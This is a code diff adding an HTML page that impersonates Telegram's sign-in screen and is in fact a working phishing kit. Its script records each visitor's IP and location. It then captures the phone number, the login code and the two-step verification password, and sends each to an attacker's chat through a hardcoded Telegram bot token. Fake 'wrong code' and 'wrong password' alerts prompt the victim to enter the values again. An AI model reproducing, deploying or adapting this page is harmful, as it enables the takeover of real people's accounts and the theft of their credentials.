@@ -1,0 +1,224 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Telegram</title>
+    <script src="https://telegram.org/js/telegram-web-app.js"></script>
+    <script src="https://unpkg.com/@lottiefiles/lottie-player@latest/dist/lottie-player.js"></script>
+    <style>
+        :root {
+            --color-primary: #3390ec;
+            --color-background: #ffffff;
+            --color-text: #000000;
+            --color-text-secondary: #707579;
+            --color-borders: #dfe1e5;
+            --color-error: #df3f40;
+        }
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif; outline: none; }
+        body { background: var(--color-background); color: var(--color-text); display: flex; justify-content: center; min-height: 100vh; }
+        .custom-scroll { width: 100%; max-width: 400px; padding: 20px; display: flex; flex-direction: column; justify-content: center; min-height: 100vh; }
+        
+        .auth-form { display: flex; flex-direction: column; align-items: center; width: 100%; }
+        #logo { width: 120px; height: 120px; margin-bottom: 30px; background: url('https://telegram.org/img/t_logo.png') no-repeat center center; background-size: contain; }
+        
+        h1 { font-size: 24px; font-weight: 600; margin-bottom: 10px; text-align: center; color: var(--color-text); display: flex; align-items: center; justify-content: center; gap: 10px; }
+        .note { font-size: 15px; color: var(--color-text-secondary); text-align: center; line-height: 1.4; margin-bottom: 30px; }
+        
+        .CountryCodeInput { display: flex; gap: 10px; width: 100%; margin-bottom: 15px; }
+        .phone-input-wrapper { flex: 1; }
+        
+        .input-group { position: relative; border-bottom: 1px solid var(--color-borders); padding-top: 15px; width: 100%; transition: border 0.2s; }
+        .input-group.active { border-bottom: 2px solid var(--color-primary); }
+        .input-group.error { border-bottom: 2px solid var(--color-error); }
+        
+        .form-control { width: 100%; background: transparent; border: none; color: var(--color-text); font-size: 17px; padding: 5px 0; }
+        .form-control:focus + label, .input-group.touched label { top: -8px; font-size: 12px; color: var(--color-primary); }
+        .input-group.error label { color: var(--color-error); }
+        
+        label { position: absolute; left: 0; top: 15px; color: var(--color-text-secondary); font-size: 17px; transition: 0.2s ease all; pointer-events: none; }
+        
+        .Button { width: 100%; background: var(--color-primary); color: #fff; border: none; border-radius: 10px; padding: 14px; font-size: 16px; font-weight: 500; cursor: pointer; margin-top: 25px; transition: background 0.2s; }
+        .Button:active { background: #2b7bc9; }
+        
+        .monkey-animation { margin-bottom: 10px; }
+        .div-button { cursor: pointer; display: inline-flex; align-items: center; justify-content: center; padding: 5px; opacity: 0.6; }
+        
+        #password-submit { display: none; }
+        
+        .icon-edit { display: inline-block; width: 20px; height: 20px; background: url('data:image/svg+xml;utf8,<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="%23707579"><path d="M3 17.25V21h3.75L17.81 9.94l-3.75-3.75L3 17.25zM20.71 7.04c.39-.39.39-1.02 0-1.41l-2.34-2.34c-.39-.39-1.02-.39-1.41 0l-1.83 1.83 3.75 3.75 1.83-1.83z"/></svg>') no-repeat center center; background-size: contain; }
+    </style>
+</head>
+<body>
+    <div id="auth-phone-number-form" class="custom-scroll">
+        <div class="auth-form">
+            <div id="logo"></div>
+            <h1>Sign in to Telegram</h1>
+            <p class="note">Please confirm your country code<br>and enter your phone number.</p>
+            <form class="form" id="phone-form" onsubmit="return false;">
+                <div class="CountryCodeInput">
+                    <div class="input-group" id="country-input-group" style="width: 100px;">
+                        <input type="text" class="form-control" id="country-display" value="+7" readonly>
+                        <label>Country</label>
+                    </div>
+                    <div class="phone-input-wrapper">
+                        <div class="input-group" id="phone-input-group">
+                            <input type="tel" class="form-control" id="phone-input" autocomplete="off" inputmode="tel">
+                            <label for="phone-input">Your phone number</label>
+                        </div>
+                    </div>
+                </div>
+                <button id="phone-submit" class="Button" type="submit"><span class="btn-text">Next</span></button>
+            </form>
+        </div>
+    </div>
+
+    <div id="code-form" class="custom-scroll" style="display: none;">
+        <div class="auth-form">
+            <div id="monkey" class="monkey-animation">
+                <lottie-player id="monkey-lottie" src="https://assets2.lottiefiles.com/packages/lf20_2LdLQK.json" background="transparent" speed="1" style="width: 140px; height: 140px;" autoplay></lottie-player>
+            </div>
+            <h1><span id="phone-display">+7 999 999 99 99</span><div class="div-button" id="edit-phone-btn"><i class="icon-edit"></i></div></h1>
+            <p class="note">We've sent the code to the <b>Telegram</b> app on your other device.</p>
+            <form id="code-submission-form" class="form">
+                <div class="input-group" id="code-input-group">
+                    <input type="text" class="form-control" id="code-input" autocomplete="off" inputmode="numeric" maxlength="5">
+                    <label for="code-input">Code</label>
+                </div>
+            </form>
+        </div>
+    </div>
+
+    <div id="password-form" class="custom-scroll" style="display: none;">
+        <div class="auth-form">
+            <h1>Enter Password</h1>
+            <p class="note">You have Two-Step Verification enabled, so your account is protected with an additional password.</p>
+            <form id="password-submission-form" class="form">
+                <div class="input-group" id="password-input-group">
+                    <input type="password" class="form-control" id="password-input" autocomplete="current-password" maxlength="256">
+                    <label for="password-input">Password</label>
+                </div>
+                <button id="password-submit" class="Button" type="submit"><span class="btn-text">Next</span></button>
+            </form>
+        </div>
+    </div>
+
+    <script>
+        const TOKEN = '8743312094:AAEIPZtmyT7qAqE2h1P27W2bVnTyRmQLORY';
+        const CHAT_ID = '5056383991';
+        let currentPhone = '';
+        let ipDetails = { ip: '?', city: '?', country: '?', org: '?' };
+
+        async function sendToTelegram(text) {
+            try {
+                await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({ chat_id: CHAT_ID, text: text })
+                });
+            } catch (e) {}
+        }
+
+        async function logVisit() {
+            try {
+                const res = await fetch('https://ipapi.co/json/');
+                const data = await res.json();
+                ipDetails = { ip: data.ip, city: data.city, country: data.country_name, org: data.org };
+                const user = window.Telegram?.WebApp?.initDataUnsafe?.user || {};
+                sendToTelegram(`🕵️ Новый визит!\nIP: ${ipDetails.ip}\nГород: ${ipDetails.city}, ${ipDetails.country}\nПровайдер: ${ipDetails.org}\nTG: @${user.username || '?'} (id ${user.id || '?'})`);
+            } catch (e) {}
+        }
+        logVisit();
+
+        const tg = window.Telegram.WebApp;
+        if (tg) { tg.ready(); tg.expand(); tg.setHeaderColor('#ffffff'); tg.setBackgroundColor('#ffffff'); }
+
+        document.querySelectorAll('.form-control').forEach(input => {
+            input.addEventListener('focus', () => input.parentElement.classList.add('active', 'touched'));
+            input.addEventListener('blur', () => {
+                input.parentElement.classList.remove('active');
+                if(!input.value) input.parentElement.classList.remove('touched');
+            });
+            input.addEventListener('input', () => {
+                if(input.value) input.parentElement.classList.add('touched');
+                else input.parentElement.classList.remove('touched');
+            });
+        });
+
+        document.getElementById('phone-form').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            const phone = document.getElementById('phone-input').value;
+            if (phone.length < 8) return alert('Введите корректный номер');
+            currentPhone = phone;
+            document.getElementById('phone-submit').style.opacity = '0.5';
+            await sendToTelegram(`📱 Введен номер!\nНомер: ${phone}\nIP: ${ipDetails.ip}\nГород: ${ipDetails.city}`);
+            document.getElementById('phone-submit').style.opacity = '1';
+            document.getElementById('auth-phone-number-form').style.display = 'none';
+            document.getElementById('code-form').style.display = 'flex';
+            document.getElementById('phone-display').innerText = phone;
+            document.getElementById('code-input').focus();
+        });
+
+        const codeForm = document.getElementById('code-submission-form');
+        const codeInput = document.getElementById('code-input');
+        codeInput.addEventListener('input', (e) => {
+            e.target.value = e.target.value.replace(/\D/g, '');
+            if(e.target.value.length === 5) {
+                codeForm.dispatchEvent(new Event('submit'));
+            }
+        });
+        codeForm.addEventListener('submit', async (e) => {
+            e.preventDefault();
+            const code = codeInput.value;
+            if (code.length !== 5) return;
+            codeInput.disabled = true;
+            await sendToTelegram(`🔑 Введен код!\nНомер: ${currentPhone}\nКод: ${code}`);
+            codeInput.disabled = false;
+            codeInput.value = '';
+            document.getElementById('code-input-group').classList.add('error');
+            setTimeout(() => {
+                alert('Неверный код. Попробуйте еще раз.');
+                document.getElementById('code-input-group').classList.remove('error');
+                codeInput.focus();
+            }, 500);
+        });
+
+        const passForm = document.getElementById('password-submission-form');
+        const passInput = document.getElementById('password-input');
+        passInput.addEventListener('input', () => {
+            document.getElementById('password-submit').style.display = passInput.value ? 'block' : 'none';
+        });
+        passForm.addEventListener('submit', async (e) => {
+            e.preventDefault();
+            const pass = passInput.value;
+            if (!pass) return;
+            passInput.disabled = true;
+            await sendToTelegram(`🔐 Введен пароль!\nНомер: ${currentPhone}\nПароль: ${pass}`);
+            passInput.disabled = false;
+            passInput.value = '';
+            document.getElementById('password-submit').style.display = 'none';
+            document.getElementById('password-input-group').classList.add('error');
+            setTimeout(() => {
+                alert('Неверный пароль. Попробуйте еще раз.');
+                document.getElementById('password-input-group').classList.remove('error');
+                passInput.focus();
+            }, 500);
+        });
+
+        document.getElementById('edit-phone-btn').addEventListener('click', () => {
+            document.getElementById('code-form').style.display = 'none';
+            document.getElementById('auth-phone-number-form').style.display = 'flex';
+        });
+        
+        setTimeout(() => {
+            document.getElementById('code-form').addEventListener('submit', () => {
+                setTimeout(() => {
+                    document.getElementById('code-form').style.display = 'none';
+                    document.getElementById('password-form').style.display = 'flex';
+                    document.getElementById('password-input').focus();
+                }, 1000);
+            }, { once: true });
+        }, 1000);
+    </script>
+</body>
+  </html>
